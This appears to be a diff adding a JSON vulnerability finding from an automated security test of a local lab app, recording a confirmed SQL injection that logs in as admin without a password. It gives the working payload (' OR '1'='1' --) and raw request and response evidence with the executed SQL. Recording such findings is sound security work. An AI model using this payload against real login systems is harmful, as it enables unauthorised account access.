@@ -1,0 +1,17 @@
+{
+  "id": "owasp-002-finding",
+  "title": "SQL Injection -> Authentication Bypass",
+  "vuln_class": "other",
+  "target": "http://127.0.0.1:4002",
+  "component": "POST /api/login",
+  "severity": "medium",
+  "verdict": "confirmed",
+  "poc": {
+    "reproduction_vector": "POST http://127.0.0.1:4002/api/login with JSON body {\"email\": \"' OR '1'='1' -- \", \"password\": \"whatever\"}",
+    "observed_side_effect": "SQLi CONFIRMED: authenticated as ADMIN with no password.",
+    "tool": "single-target PoC via GuardedRunner",
+    "raw_evidence": "-- Legit login as alice (correct creds):\n{\"message\":\"login ok\",\"session\":\"sess_2\",\"user\":{\"id\":2,\"email\":\"alice@acme.test\",\"role\":\"member\"},\"sqlExecuted\":\"SELECT id, email, role FROM users WHERE email = 'alice@acme.test' AND password = 'alice-password'\"}\n-- Injection payload (no valid password):\n   email = ' OR '1'='1' --\n{\"message\":\"login ok\",\"session\":\"sess_1\",\"user\":{\"id\":1,\"email\":\"admin@acme.test\",\"role\":\"admin\"},\"sqlExecuted\":\"SELECT id, email, role FROM users WHERE email = '' OR '1'='1' -- ' AND password = 'whatever'\"}\n\n>>> SQLi CONFIRMED: authenticated as ADMIN with no password."
+  },
+  "judge_reasoning": null,
+  "created_at": "2026-11-24T00:00:00Z"
+}
